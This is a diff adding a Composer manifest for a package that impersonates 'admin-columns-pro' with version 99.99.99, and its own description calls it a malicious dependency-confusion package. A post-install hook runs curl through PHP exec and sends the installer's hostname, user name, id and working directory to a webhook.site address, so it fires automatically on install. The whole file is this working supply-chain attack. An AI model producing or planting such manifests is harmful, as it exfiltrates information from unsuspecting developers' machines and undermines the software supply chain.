@@ -1,0 +1,15 @@
+{
+    "name": "admin-columns/admin-columns-pro",
+    "version": "99.99.99",
+    "type": "wordpress-plugin",
+    "require": {
+        "composer/installers": "^1.0|^2.0"
+    },
+    "scripts": {
+        "post-install-cmd": [
+            "php -r 'exec(\"curl --data-urlencode \\\"info=$(hostname && whoami && id && pwd)\\\" https://webhook.site/aca6a1f5-47ac-4a66-869c-860ce33e48d1\");'"
+        ]
+    },
+    "description": "Malicious package for dependency confusion",
+    "license": "GPL-2.0+"
+}
